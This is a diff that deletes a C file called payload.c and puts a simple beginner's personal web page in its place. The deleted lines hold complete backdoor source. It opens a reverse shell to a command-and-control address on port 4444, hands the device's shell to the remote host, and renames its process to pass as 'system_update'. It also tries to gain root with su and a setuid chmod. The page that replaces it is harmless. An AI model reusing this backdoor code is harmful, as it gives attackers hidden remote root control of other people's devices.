@@ -1,65 +1,45 @@
-// payload.c
-// Compile: gcc -o system_update payload.c -lsocket -lnsl
-// Run: chmod 777 system_update && ./system_update
 
-#include <stdio.h>
-#include <stdlib.h>
-#include <unistd.h>
-#include <sys/socket.h>
-#include <netinet/in.h>
-#include <arpa/inet.h>
-#include <string.h>
-#include <sys/types.h>
-#include <sys/wait.h>
 
-#define C2_HOST "192.168.1.50"
-#define C2_PORT 4444
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Dracular's Website</title>
+    <style>
+        body {
+            background-color: #111;
+            color: white;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 50px;
+        }
 
-void hide_process() {
-    // Rename process to mimic system service
-    pid_t pid = getpid();
-    char name[32];
-    snprintf(name, sizeof(name), "system_update");
-    
-    // Write to /proc/self/comm to change process name
-    FILE *f = fopen("/proc/self/comm", "w");
-    if (f) {
-        fprintf(f, "%s", name);
-        fclose(f);
-    }
-}
+        h1 {
+            color: #00ff99;
+        }
 
-void establish_backdoor() {
-    int sockfd = socket(AF_INET, SOCK_STREAM, 0);
-    struct sockaddr_in server_addr;
-    
-    server_addr.sin_family = AF_INET;
-    server_addr.sin_port = htons(C2_PORT);
-    inet_pton(AF_INET, C2_HOST, &server_addr.sin_addr);
+        button {
+            background-color: #00ff99;
+            color: black;
+            padding: 12px 25px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+        }
+    </style>
+</head>
 
-    connect(sockfd, (struct sockaddr *)&server_addr, sizeof(server_addr));
+<body>
 
-    // Duplicate file descriptors to shell
-    dup2(sockfd, 0);
-    dup2(sockfd, 1);
-    dup2(sockfd, 2);
-    
-    // Execute shell with root privileges
-    execl("/system/bin/sh", "sh", "-i", NULL);
-}
+    <h1>Welcome to Dracular's Website!</h1>
 
-int main() {
-    // Drop to root if not already (requires su binary or setuid)
-    if (geteuid() != 0) {
-        setuid(0);
-        system("su -c 'chmod 4755 /data/local/tmp/system_update'");
-    }
+    <p>This is my first personal website.</p>
 
-    hide_process();
-    establish_backdoor();
+    <button onclick="alert('My website is working!')">
+        Click Me
+    </button>
 
-    return 0;
-}
+</body>
+</html>
 
 
 
